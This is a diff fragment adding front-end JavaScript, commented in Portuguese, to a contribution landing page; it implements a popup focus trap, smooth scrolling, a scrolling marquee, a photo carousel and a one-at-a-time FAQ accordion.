+    pop.addEventListener('keydown', function(e){
+      if (e.key !== 'Tab') return;
+      var f = pop.querySelectorAll('button, a[href]');
+      if (!f.length) return;
+      var primeiro = f[0], ultimo = f[f.length - 1];
+      if (e.shiftKey && document.activeElement === primeiro) { e.preventDefault(); ultimo.focus(); }
+      else if (!e.shiftKey && document.activeElement === ultimo) { e.preventDefault(); primeiro.focus(); }
+    });
+  })();
+
+  /* --- scroll suave --- */
+  function goTo(el){
+    if (!el) return;
+    var y = el.getBoundingClientRect().top + window.scrollY - 20;
+    window.scrollTo({ top: Math.max(0, y), behavior: reduce ? 'auto' : 'smooth' });
+  }
+  document.querySelectorAll('.js-cta').forEach(function(b){
+    b.addEventListener('click', function(){ goTo(document.getElementById('contribuicao')); });
+  });
+  document.querySelectorAll('a[href^="#"]:not([data-checkout])').forEach(function(a){
+    a.addEventListener('click', function(ev){
+      var t = document.getElementById(a.getAttribute('href').slice(1));
+      if (t) { ev.preventDefault(); goTo(t); }
+    });
+  });
+  /* --- carrossel contínuo: duplica os itens e ajusta a velocidade --- */
+  (function(){
+    var mq = document.getElementById('marquee');
+    if (!mq) return;
+    var originais = Array.prototype.slice.call(mq.children);
+    originais.forEach(function(li){
+      var c = li.cloneNode(true);
+      c.setAttribute('aria-hidden', 'true');
+      var cImg = c.querySelector('img');
+      if (cImg) cImg.alt = '';
+      mq.appendChild(c);
+    });
+    /* velocidade constante (~45px/s) em qualquer largura de tela */
+    function ritmo(){
+      var metade = mq.scrollWidth / 2;
+      mq.style.setProperty('--marquee-dur', Math.max(20, metade / 45) + 's');
+    }
+    ritmo();
+    window.addEventListener('resize', ritmo, { passive: true });
+  })();
+
+  /* --- carrossel de fotos --- */
+  (function(){
+    var track = document.getElementById('track');
+    var dotsBox = document.getElementById('dots');
+    if (!track) return;
+
+    var slides = Array.prototype.slice.call(track.querySelectorAll('.slide'));
+    var prev = document.querySelector('.car-prev');
+    var next = document.querySelector('.car-next');
+    if (!slides.length) return;
+
+    /* dots */
+    var dots = slides.map(function(_, i){
+      var d = document.createElement('button');
+      d.type = 'button';
+      d.className = 'dot';
+      d.setAttribute('aria-label', 'Ir para a foto ' + (i + 1));
+      d.addEventListener('click', function(){ stopAuto(); scrollToSlide(i); });
+      dotsBox.appendChild(d);
+      return d;
+    });
+
+    /* posição de scroll que encosta o slide i no início da área visível */
+    function offsetOf(i){
+      var pad = parseFloat(getComputedStyle(track).paddingLeft) || 0;
+      var tr = track.getBoundingClientRect();
+      var sr = slides[i].getBoundingClientRect();
+      return track.scrollLeft + (sr.left - tr.left) - pad;
+    }
+
+    /* índice do slide atualmente alinhado */
+    function current(){
+      var best = 0, dist = Infinity;
+      for (var i = 0; i < slides.length; i++) {
+        var d = Math.abs(offsetOf(i) - track.scrollLeft);
+        if (d < dist) { dist = d; best = i; }
+      }
+      return best;
+    }
+
+    function scrollToSlide(i){
+      i = Math.max(0, Math.min(slides.length - 1, i));
+      track.scrollTo({
+        left: Math.max(0, offsetOf(i)),
+        behavior: reduce ? 'auto' : 'smooth'
+      });
+    }
+
+    function sync(){
+      var i = current();
+      dots.forEach(function(d, n){
+        d.classList.toggle('on', n === i);
+        d.setAttribute('aria-current', n === i ? 'true' : 'false');
+      });
+      var maxScroll = track.scrollWidth - track.clientWidth;
+      prev.disabled = track.scrollLeft <= 2;
+      next.disabled = track.scrollLeft >= maxScroll - 2;
+    }
+
+    prev.addEventListener('click', function(){ stopAuto(); scrollToSlide(current() - 1); });
+    next.addEventListener('click', function(){ stopAuto(); scrollToSlide(current() + 1); });
+
+    var raf;
+    track.addEventListener('scroll', function(){
+      cancelAnimationFrame(raf);
+      raf = requestAnimationFrame(sync);
+    }, { passive: true });
+    window.addEventListener('resize', sync, { passive: true });
+
+    /* arrastar com o mouse no desktop — no touch o scroll nativo já resolve */
+    var down = false, startX = 0, startLeft = 0;
+    track.addEventListener('pointerdown', function(e){
+      if (e.pointerType === 'touch') return;
+      down = true;
+      startX = e.clientX;
+      startLeft = track.scrollLeft;
+      track.classList.add('grabbing');
+      stopAuto();
+    });
+    window.addEventListener('pointermove', function(e){
+      if (!down) return;
+      e.preventDefault();
+      track.scrollLeft = startLeft - (e.clientX - startX);
+    });
+    window.addEventListener('pointerup', function(){
+      if (!down) return;
+      down = false;
+      track.classList.remove('grabbing');
+      scrollToSlide(current());
+    });
+
+    /* passagem automática, para de vez assim que o usuário interage */
+    var timer = null, paused = false;
+    function stopAuto(){ if (timer) { clearInterval(timer); timer = null; } }
+    function startAuto(){
+      if (reduce || timer) return;
+      timer = setInterval(function(){
+        if (paused || document.hidden) return;
+        if (track.scrollLeft >= track.scrollWidth - track.clientWidth - 2) scrollToSlide(0);
+        else scrollToSlide(current() + 1);
+      }, 4200);
+    }
+    ['mouseenter','focusin'].forEach(function(ev){ track.addEventListener(ev, function(){ paused = true; }); });
+    ['mouseleave','focusout'].forEach(function(ev){ track.addEventListener(ev, function(){ paused = false; }); });
+    track.addEventListener('touchstart', stopAuto, { passive: true });
+
+    sync();
+    startAuto();
+  })();
+
+  /* --- FAQ: apenas um aberto por vez --- */
+  var items = document.querySelectorAll('.faq-item');
+  function close(it){
+    it.classList.remove('open');
+    it.querySelector('.faq-a').style.maxHeight = '0px';
+    it.querySelector('.faq-q').setAttribute('aria-expanded', 'false');
+  }
+  function open(it){
+    var p = it.querySelector('.faq-a');
+    it.classList.add('open');
+    it.querySelector('.faq-q').setAttribute('aria-expanded', 'true');
+    p.style.maxHeight = p.scrollHeight + 'px';
+  }
+  items.forEach(function(it){
+    it.querySelector('.faq-q').addEventListener('click', function(){
+      var was = it.classList.contains('open');
+      items.forEach(close);
+      if (!was) open(it);
+    });
+  });
+  window.addEventListener('resize', function(){
+    items.forEach(function(it){
+      if (it.classList.contains('open')) {
+        var p = it.querySelector('.faq-a');
+        p.style.maxHeight = p.scrollHeight + 'px';
+      }
+    });
+  }, { passive: true });
+
+})();
+}catch(__marvErr){}</script>
+
+
+
+</body></html>
+
+
